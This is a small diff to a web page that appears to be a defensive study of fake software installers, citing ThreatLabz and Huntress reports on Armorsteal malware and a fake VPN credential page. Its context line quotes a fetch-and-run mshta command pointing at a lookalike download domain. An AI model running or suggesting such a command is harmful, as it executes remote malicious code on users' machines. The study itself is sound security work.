@@ -337,7 +337,7 @@ mshta https://download.version-516.com/claude</code></pre>
     <section class="study-chapter" id="reported-cases" aria-labelledby="masq-cases">
       <h2 id="masq-cases">A genuine install can run alongside unauthorized activity</h2>
       <p class="study-lead" data-research-question="downstream">ThreatLabz linked Chocolatey and Microsoft Activation Scripts lookalikes to Armorsteal. In the analyzed Chocolatey path, the genuine installer ran while a separate unauthorized component was staged. This finding applies to the reviewed sample. <a href="https://www.zscaler.com/blogs/security-research/seo-poisoning-campaign-delivers-new-armorsteal-malware">ThreatLabz’s sample analysis</a></p>
-      {% include trend-investigation.html study="masq" part="workbench" %}
+      {% include trend-investigation.html study="masq" part="workbench" compact=true %}
       <h3>A separate route through a credential form</h3>
       <p class="study-prose">In October 2026, Huntress documented a WatchGuard VPN lookalike whose page offered a legitimate installer and used a separate credential collector. The investigation established the visit and page behavior. The investigated user’s submission remained unconfirmed. <a href="https://www.huntress.com/blog/fake-watchguard-vpn-credential-phishing">Huntress’s investigation</a></p>
     </section>
